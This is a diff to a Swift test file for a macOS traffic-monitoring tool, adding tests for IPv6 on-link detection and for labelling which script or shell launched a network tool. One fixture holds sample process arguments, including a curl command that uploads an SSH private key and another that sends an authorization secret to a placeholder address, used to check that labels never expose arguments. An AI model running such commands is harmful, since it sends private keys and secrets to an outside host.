@@ -28,9 +28,8 @@ final class TrafficRecordTests: XCTestCase {
     static func record(_ action: PflogRecord.Action = .pass, _ direction: PflogRecord.Direction = .outbound,
                        remote: String = "93.184.216.34", port: Int = 443, localPort: Int = 50000,
                        transport: SocketEntry.Transport = .tcp, opens: Bool = true,
-                       question: String? = nil) -> PflogRecord {
-        let here = "192.168.1.126"
-        return PflogRecord(
+                       question: String? = nil, here: String = "192.168.1.126") -> PflogRecord {
+        PflogRecord(
             action: action, direction: direction, ruleset: "tidegate", transport: transport,
             source: direction == .outbound ? here : remote,
             sourcePort: direction == .outbound ? localPort : port,
@@ -63,6 +62,85 @@ final class TrafficRecordTests: XCTestCase {
         XCTAssertEqual(entry.port, 22, "the service someone tried to reach on this Mac")
         XCTAssertNil(entry.program, "an incoming packet has no program here")
         XCTAssertFalse(entry.allowed)
+    }
+
+    func testANeighbourOnThisMacsIPv6NetworkIsMarkedOnLink() throws {
+        // A8: a global IPv6 address in this Mac's own /64 is a device on the
+        // same network, not the internet.
+        let recorder = TrafficRecorder(directory: directory, now: at(14, 9), calendar: calendar)
+        recorder.add(Self.record(.drop, .inbound, remote: "2001:db8:5:1::40", port: 51515, localPort: 22,
+                                 here: "2001:db8:5:1::126"),
+                     program: nil, away: false, at: at(14, 9))
+        recorder.add(Self.record(.drop, .inbound, remote: "2001:db8:9:1::40", port: 51515, localPort: 22,
+                                 here: "2001:db8:5:1::126"),
+                     program: nil, away: false, at: at(14, 9))
+        let byRemote = Dictionary(uniqueKeysWithValues: recorder.current.entries.values.map { ($0.remote, $0) })
+        XCTAssertEqual(byRemote["2001:db8:5:1::40"]?.onLink, true)
+        XCTAssertNil(byRemote["2001:db8:9:1::40"]?.onLink, "another /64 is elsewhere")
+    }
+
+    // MARK: A9: what ran a general tool
+
+    func testTheScriptARealShellRunsIsRead() throws {
+        // The kernel's command line, read from a live process.
+        try FileManager.default.createDirectory(atPath: directory, withIntermediateDirectories: true)
+        let script = (directory as NSString).appendingPathComponent("job.sh")
+        try "sleep 5\n".write(toFile: script, atomically: true, encoding: .utf8)
+        let shell = Process()
+        shell.executableURL = URL(fileURLWithPath: "/bin/sh")
+        shell.arguments = [script]
+        try shell.run()
+        defer { shell.terminate() }
+        Thread.sleep(forTimeInterval: 0.2)
+        XCTAssertEqual(ProgramLabel.script(shell.processIdentifier, arguments: ProcessFacts.arguments(of:),
+                                           path: ProcessFacts.path(of:)), script)
+        XCTAssertNil(ProgramLabel.script(getpid(), arguments: ProcessFacts.arguments(of:),
+                                         path: ProcessFacts.path(of:)), "not an interpreter")
+
+        // Its `sleep`, a general tool, labelled end to end as the daemon does.
+        var children = [pid_t](repeating: 0, count: 8)
+        let found = proc_listchildpids(shell.processIdentifier, &children,
+                                       Int32(children.count * MemoryLayout<pid_t>.stride))
+        let sleeper = try XCTUnwrap(children.prefix(Int(max(0, found))).first { $0 > 0 }, "no child")
+        let label = try XCTUnwrap(ProgramLabel.of(pid: sleeper, knownApps: []))
+        XCTAssertEqual(label.path, "/bin/sleep")
+        // macOS's /bin/sh hands over to bash, so the parent may be either.
+        XCTAssertTrue(["started by sh (\(script))", "started by bash (\(script))"].contains(label.runBy ?? ""),
+                      label.runBy ?? "nil")
+    }
+
+    func testTheRunByNamesTheScriptsNotTheirArguments() {
+        let paths: [pid_t: String] = [
+            1: "/sbin/launchd", 10: "/bin/bash", 20: "/usr/bin/curl",
+            30: "/Applications/Xcode.app/Contents/Developer/Library/Frameworks/Python3.framework/Versions/3.9/"
+                + "Resources/Python.app/Contents/MacOS/Python",
+            40: "/bin/zsh", 50: "/usr/bin/curl",
+        ]
+        let argv: [pid_t: [String]] = [
+            10: ["bash", "/Users/a/Library/.x/run.sh", "--token", "s3cret"],
+            20: ["curl", "-d", "@/Users/a/.ssh/id_ed25519", "https://203.0.113.5/"],
+            30: ["Python", "-u", "/tmp/x.py"],
+            40: ["zsh", "-lc", "curl -H 'Authorization: s3cret' https://203.0.113.5"],
+        ]
+        let parents: [pid_t: pid_t] = [10: 1, 20: 10, 30: 1, 50: 40]
+        func runBy(_ pid: pid_t) -> String? {
+            ProgramLabel.runBy(pid: pid, arguments: { argv[$0] }, parent: { parents[$0] }, path: { paths[$0] })
+        }
+        XCTAssertEqual(runBy(20), "started by bash (/Users/a/Library/.x/run.sh)")
+        XCTAssertEqual(runBy(30), "running /tmp/x.py, started by launchd (a background job)")
+        XCTAssertEqual(runBy(50), "started by zsh (inline code)")
+        for pid in [20, 30, 50] as [pid_t] {
+            XCTAssertFalse(runBy(pid)?.contains("s3cret") == true, "never an argument but the script")
+            XCTAssertFalse(runBy(pid)?.contains("id_ed25519") == true)
+        }
+    }
+
+    func testProcessArgumentsAreParsedFromTheKernelsLayout() {
+        var bytes = withUnsafeBytes(of: Int32(2)) { Array($0) }
+        bytes += Array("/bin/sh".utf8) + [0, 0, 0, 0] + Array("sh".utf8) + [0] + Array("/tmp/a.sh".utf8) + [0]
+        bytes += Array("HOME=/var/root".utf8) + [0]
+        XCTAssertEqual(ProcessFacts.parseArguments(bytes), ["sh", "/tmp/a.sh"], "the environment is not argv")
+        XCTAssertNil(ProcessFacts.parseArguments([1, 0]), "too short")
     }
 
     func testNamesLookedUpAreKept() {
